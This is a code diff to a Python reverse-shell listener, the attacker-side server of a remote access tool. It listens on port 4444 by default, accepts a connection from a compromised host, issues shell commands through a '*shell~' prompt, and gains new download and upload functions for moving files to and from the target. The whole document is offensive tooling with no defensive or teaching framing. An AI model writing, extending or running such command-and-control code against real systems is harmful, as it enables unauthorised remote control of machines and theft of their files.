@@ -10,6 +10,13 @@ port = int(portInput) if portInput else 4444
 
 socketConnection = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
 
+socketConnection.bind((ip, port))
+socketConnection.listen(5)
+print(f"Listening for incoming connections on {ip}:{port}...")
+
+clientSocket, clientAddress = socketConnection.accept()
+print(f"Connection established with {clientAddress}")
+
 def reliableSend(data):
     jsonData = json.dumps(data)
     clientSocket.send(jsonData.encode())
@@ -22,8 +29,32 @@ def reliableRecv():
             return json.loads(data)
         except ValueError:
             continue
-        
-def target_communication():
+
+def downloadFile(fileName):
+    with open(fileName, 'wb') as file:
+        clientSocket.settimeout(1)
+        chunk = clientSocket.recv(1024)
+        while chunk:
+            file.write(chunk)
+            try:
+                chunk = clientSocket.recv(1024)
+            except socket.timeout as e:
+                break   
+    clientSocket.settimeout(None)
+
+def uploadFile(fileName):
+    with open(fileName, 'rb') as file:
+        clientSocket.settimeout(1)
+        chunk = file.read(1024)
+        while chunk:
+            clientSocket.send(chunk)
+            try:
+                chunk = file.read(1024)
+            except socket.timeout as e:
+                break
+    clientSocket.settimeout(None)
+
+def targetCommunication():
     while True:
         command = input("*shell~%s: " % str(clientAddress))
         reliableSend(command)
@@ -33,15 +64,14 @@ def target_communication():
             pass
         elif command.lower() == 'clear':
             subprocess.run('clear', shell=True)
+        elif command[:8].lower() == 'download':
+            fileName = command[9:]
+            downloadFile(fileName)
+        elif command[:6].lower() == 'upload':
+            fileName = command[7:]
+            uploadFile(fileName)
         else:
             result = reliableRecv()
             print(result)
 
-socketConnection.bind((ip, port))
-socketConnection.listen(5)
-print(f"Listening for incoming connections on {ip}:{port}...")
-
-clientSocket, clientAddress = socketConnection.accept()
-print(f"Connection established with {clientAddress}")
-
-target_communication()
+targetCommunication()
